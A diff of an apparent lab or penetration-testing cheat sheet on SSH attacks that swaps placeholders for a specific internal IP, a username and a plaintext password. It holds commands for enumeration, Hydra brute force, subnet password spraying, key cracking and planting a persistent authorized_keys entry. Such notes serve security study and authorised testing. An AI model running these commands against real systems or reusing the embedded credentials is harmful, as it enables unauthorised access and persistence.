@@ -23,10 +23,10 @@ Identify valid users, determine authentication mechanisms (password vs. key), ex
 
 ```bash
 # Nmap Scripting Engine (NSE)
-nmap -p 22 --script ssh-hostkey,ssh-auth-methods,ssh2-enum-algos <TARGET_IP> -oA ssh_enum
+nmap -p 22 --script ssh-hostkey,ssh-auth-methods,ssh2-enum-algos 172.16.5.25 -oA ssh_enum
 
 # SSH Audit (Comprehensive config check)
-ssh-audit <TARGET_IP>
+ssh-audit 172.16.5.25
 ```
 
 ## Manual
@@ -35,13 +35,13 @@ ssh-audit <TARGET_IP>
 
 ```bash
 # Verbose connection (reveals auth methods without logging in)
-ssh -v user@<TARGET_IP>
+ssh -v user@172.16.5.25
 
 # Check supported auth methods explicitly
-ssh -o "PreferredAuthentications=none" user@<TARGET_IP>
+ssh -o "PreferredAuthentications=none" user@172.16.5.25
 
 # Raw banner grab
-nc -nv <TARGET_IP> 22
+nc -nv 172.16.5.25 22
 ```
 
 > [!CHECK]  
@@ -96,14 +96,14 @@ nc -nv <TARGET_IP> 22
 
 ```bash
 # Verify password auth is active
-ssh -v test@<TARGET_IP> 2>&1 | grep "keyboard-interactive\|password"
+ssh -v test@172.16.5.25 2>&1 | grep "keyboard-interactive\|password"
 ```
 
 ### EXPLOIT
 
 ```bash
 # Hydra (Targeted)
-hydra -l <USER> -P /usr/share/seclists/Passwords/darkweb2017-top1000.txt ssh://<TARGET_IP> -t 4
+hydra -l forend -P /usr/share/seclists/Passwords/darkweb2017-top1000.txt ssh://172.16.5.25 -t 4
 
 # Netexec (Subnet Spray)
 netexec ssh 192.168.1.0/24 -u users.txt -p passwords.txt
@@ -115,7 +115,7 @@ netexec ssh 192.168.1.0/24 -u users.txt -p passwords.txt
 ### VERIFY
 
 ```bash
-netexec ssh <IP> -u <user> -p <pass> -x "id"
+netexec ssh 172.16.5.25 -u forend -p Klmcargo2 -x "id"
 ```
 
 ---
@@ -137,7 +137,7 @@ chmod 600 id_rsa
 
 ```bash
 # Attempt login
-ssh -i id_rsa <USER>@<TARGET_IP>
+ssh -i id_rsa forend@172.16.5.25
 
 # If key is encrypted (passphrase protected)
 ssh2john id_rsa > hash.txt
@@ -177,7 +177,7 @@ set USER_FILE /usr/share/seclists/Usernames/Names/names.txt
 run
 
 # Nmap Script
-nmap -p 22 --script ssh-brute --script-args userdb=users.txt <TARGET_IP>
+nmap -p 22 --script ssh-brute --script-args userdb=users.txt 172.16.5.25
 ```
 
 > [!WARNING]  
@@ -209,7 +209,7 @@ chmod 600 ~/.ssh/authorized_keys
 
 ```bash
 # Test persistence from attack box
-ssh -i your_private_key user@<TARGET_IP>
+ssh -i your_private_key user@172.16.5.25
 ```
 
 ---
@@ -266,13 +266,13 @@ SSH ATTACKS
 
 |Goal|Command|
 |---|---|
-|Verbose Connect|`ssh -v user@<IP>`|
-|Check Auth Methods|`ssh -o "PreferredAuthentications=none" user@<IP>`|
-|Brute Force|`hydra -L users.txt -P pass.txt ssh://<IP> -t 4`|
-|Key Login|`ssh -i key.pem user@<IP>`|
+|Verbose Connect|`ssh -v user@172.16.5.25`|
+|Check Auth Methods|`ssh -o "PreferredAuthentications=none" user@172.16.5.25`|
+|Brute Force|`hydra -L users.txt -P pass.txt ssh://172.16.5.25 -t 4`|
+|Key Login|`ssh -i key.pem user@172.16.5.25`|
 |Fix Key Perms|`chmod 600 key.pem`|
 |Crack Key|`ssh2john key > hash && john hash`|
-|User Enum|`ssh-audit <IP>` or `msf ssh_enumusers`|
+|User Enum|`ssh-audit 172.16.5.25` or `msf ssh_enumusers`|
 |Post-Exploit|`cat ~/.ssh/known_hosts`|
 |Persistence|`echo "pub-key" >> ~/.ssh/authorized_keys`|
 
